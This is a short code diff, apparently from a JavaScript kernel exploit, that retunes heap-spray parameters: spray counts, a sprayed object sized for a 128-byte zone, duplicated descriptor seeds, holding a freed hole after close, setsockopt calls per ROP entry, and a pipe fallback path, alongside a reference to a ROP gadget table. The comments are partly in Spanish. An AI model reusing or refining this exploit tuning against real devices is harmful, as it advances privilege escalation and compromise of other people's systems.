@@ -47,16 +47,15 @@ const GADGETS = {
 const HOST = { page: 0x130000, free: 0x130730, last: 0x131000 };
 
 const TUNE = {
-  sprays:  256,   // pipe-path: raised for no-kqfilter coverage
-  object:  104,
+  sprays:  512,   /* sube cobertura en pipe fallback */
+  object:  104,   /* sprayed object, falls into the 128 byte zone */
   window:  0x4000,
   entries: 420,
   stride:  0x90,
-  seed:    80,    // pipe-path: more dup seeds before spray
-  spare:   32,    // pipe-path: hold hole longer post-close
-  units:   15,
-  batch:   60,
-  ceiling: 63,
+  seed:    80,    /* más dup seeds antes del spray */
+  spare:   32,    /* más descriptores de respaldo tras close */
+  batch:   60,    /* setsockopt per rop entry */
+  ceiling: 63,    /* how far up to look for a free unit */
 };
 
 const PROBE_NODES = ["/dev/rng", "/dev/urandom", "/dev/random", "/dev/zero", "/dev/null"];
